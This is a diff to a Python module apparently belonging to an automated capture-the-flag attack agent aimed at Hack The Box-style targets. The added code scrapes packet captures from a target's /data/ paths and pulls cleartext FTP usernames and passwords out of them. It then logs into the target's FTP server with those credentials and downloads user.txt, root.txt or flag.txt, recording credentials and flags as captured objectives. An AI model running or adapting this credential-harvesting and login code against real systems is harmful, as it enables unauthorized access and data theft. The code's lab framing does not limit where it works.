@@ -5,11 +5,13 @@ import io
 import re
 from datetime import datetime
 from typing import Any, Dict, List, Optional
-from urllib.error import URLError
+from urllib.error import HTTPError, URLError
+from urllib.parse import urlparse
 from urllib.request import Request, urlopen
 
 
-DEFAULT_FLAG_PATTERN = r"FLAG\{[^}]+\}"
+DEFAULT_FLAG_PATTERN = r"(HTB\{[^}]+\}|FLAG\{[^}]+\})"
+HEX_FLAG_PATTERN = r"\b[a-fA-F0-9]{32}\b"
 FTP_TEXT_CANDIDATES = ("flag", "user", "root", "readme", "note", "todo")
 
 
@@ -22,6 +24,17 @@ def _fetch_text(url: str, user_agent: str = "ot-ctf-agent/0.1", timeout: int = 3
         request = Request(url, headers={"User-Agent": user_agent})
         with urlopen(request, timeout=timeout) as response:
             return {"ok": True, "body": response.read().decode("utf-8", errors="replace")}
+    except URLError as exc:
+        return {"ok": False, "reason": f"connection_failed:{exc.reason}"}
+
+
+def _fetch_bytes(url: str, user_agent: str = "ot-ctf-agent/0.1", timeout: int = 5) -> Dict[str, Any]:
+    try:
+        request = Request(url, headers={"User-Agent": user_agent})
+        with urlopen(request, timeout=timeout) as response:
+            return {"ok": True, "body": response.read(2_000_000), "status": response.status, "url": response.geturl()}
+    except HTTPError as exc:
+        return {"ok": False, "reason": f"http_error:{exc.code}"}
     except URLError as exc:
         return {"ok": False, "reason": f"connection_failed:{exc.reason}"}
 
@@ -49,6 +62,13 @@ def _flag_pattern(asset: Dict[str, Any]) -> str:
     return asset.get("flag_pattern", DEFAULT_FLAG_PATTERN)
 
 
+def _is_high_confidence_flag(url: str, evidence: str) -> bool:
+    if re.fullmatch(DEFAULT_FLAG_PATTERN, evidence):
+        return True
+    path = urlparse(url).path.lower()
+    return bool(re.fullmatch(HEX_FLAG_PATTERN, evidence) and any(name in path for name in ("user.txt", "root.txt", "flag.txt")))
+
+
 def capture_flag_objective(asset: Dict[str, Any]) -> Optional[Dict[str, Any]]:
     flag_urls = list(asset.get("flag_urls", []))
     if asset.get("flag_url"):
@@ -70,9 +90,11 @@ def capture_flag_objective(asset: Dict[str, Any]) -> Optional[Dict[str, Any]]:
             last_reason = fetched["reason"]
             continue
 
-        match = re.search(pattern, fetched["body"])
+        match = re.search(pattern, fetched["body"]) or re.search(HEX_FLAG_PATTERN, fetched["body"])
         if match:
-            return _objective_result(asset, "flag_captured", True, source=flag_url, evidence=match.group(0))
+            evidence = match.group(0)
+            objective_type = "flag_captured" if _is_high_confidence_flag(flag_url, evidence) else "flag_candidate"
+            return _objective_result(asset, objective_type, True, source=flag_url, evidence=evidence)
 
     return _objective_result(asset, "flag_captured", False, source=flag_urls[-1], reason=last_reason)
 
@@ -185,10 +207,97 @@ def ftp_objectives(asset: Dict[str, Any]) -> List[Dict[str, Any]]:
     return results
 
 
+def _extract_ftp_credentials_from_pcap(data: bytes) -> Optional[Dict[str, str]]:
+    text = data.decode("latin-1", errors="ignore")
+    users = re.findall(r"USER\s+([^\r\n]+)", text, re.I)
+    passwords = re.findall(r"PASS\s+([^\r\n]+)", text, re.I)
+    if users and passwords:
+        return {"username": users[0].strip(), "password": passwords[0].strip()}
+    return None
+
+
+def cap_pcap_objectives(asset: Dict[str, Any]) -> List[Dict[str, Any]]:
+    base_url = asset.get("base_url")
+    target = asset.get("ip")
+    if not base_url or not target or 21 not in asset.get("open_ports", []):
+        return []
+
+    results: List[Dict[str, Any]] = []
+    credentials: Optional[Dict[str, str]] = None
+    credential_source = None
+    for idx in range(0, 6):
+        url = _join_url(base_url, f"/data/{idx}")
+        fetched = _fetch_bytes(url)
+        if not fetched["ok"]:
+            continue
+        credentials = _extract_ftp_credentials_from_pcap(fetched["body"])
+        if credentials:
+            credential_source = url
+            results.append(
+                _objective_result(
+                    asset,
+                    "credential_found",
+                    True,
+                    source=url,
+                    evidence=f"{credentials['username']}:{credentials['password']}",
+                )
+            )
+            break
+
+    if not credentials:
+        return results
+
+    try:
+        with ftplib.FTP() as ftp:
+            ftp.connect(target, 21, timeout=5)
+            ftp.login(credentials["username"], credentials["password"])
+            results.append(
+                _objective_result(
+                    asset,
+                    "access_proven",
+                    True,
+                    source=f"ftp://{target}/",
+                    evidence=f"ftp_login:{credentials['username']}",
+                )
+            )
+
+            for name in ("user.txt", "root.txt", "flag.txt"):
+                buffer = io.BytesIO()
+                try:
+                    ftp.retrbinary(f"RETR {name}", buffer.write, blocksize=8192)
+                except ftplib.Error:
+                    continue
+                body = buffer.getvalue()[:65536].decode("utf-8", errors="replace")
+                match = re.search(HEX_FLAG_PATTERN, body) or re.search(_flag_pattern(asset), body)
+                if match:
+                    results.append(
+                        _objective_result(
+                            asset,
+                            "flag_captured",
+                            True,
+                            source=f"ftp://{target}/{name}",
+                            evidence=match.group(0),
+                        )
+                    )
+                    break
+    except (OSError, ftplib.Error) as exc:
+        results.append(
+            _objective_result(
+                asset,
+                "access_proven",
+                False,
+                source=credential_source or f"ftp://{target}/",
+                reason=f"ftp_credential_login_failed:{exc}",
+            )
+        )
+
+    return results
+
+
 def run_objectives(assets: List[Dict[str, Any]]) -> List[Dict[str, Any]]:
     results: List[Dict[str, Any]] = []
     for asset in assets:
-        for objective in (ftp_objectives, capture_flag_objective, access_objective, cve_objective):
+        for objective in (cap_pcap_objectives, ftp_objectives, capture_flag_objective, access_objective, cve_objective):
             result = objective(asset)
             if isinstance(result, list):
                 results.extend(result)
